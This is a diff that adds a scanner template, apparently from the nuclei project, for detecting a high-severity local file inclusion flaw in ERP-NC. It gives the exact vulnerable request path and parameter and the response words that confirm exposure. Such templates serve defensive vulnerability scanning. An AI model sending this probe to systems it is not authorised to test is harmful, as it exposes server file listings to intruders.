@@ -1,0 +1,33 @@
+id: erp-nc-directory-traversal
+name: ERP-NC - Local File Inclusion
+author: pikpikcu
+severity: high
+description: ERP-NC is vulnerable to local file inclusion.
+tags:
+- lfi
+- erp-nc
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/wH5luLISE_G381W2ssv93g
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /NCFindWeb?service=IPreAlertConfigService&filename=
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - Client
+    - ncwslogin.jsp
+    - admin.jsp
+  - type: status
+    status:
+    - 200
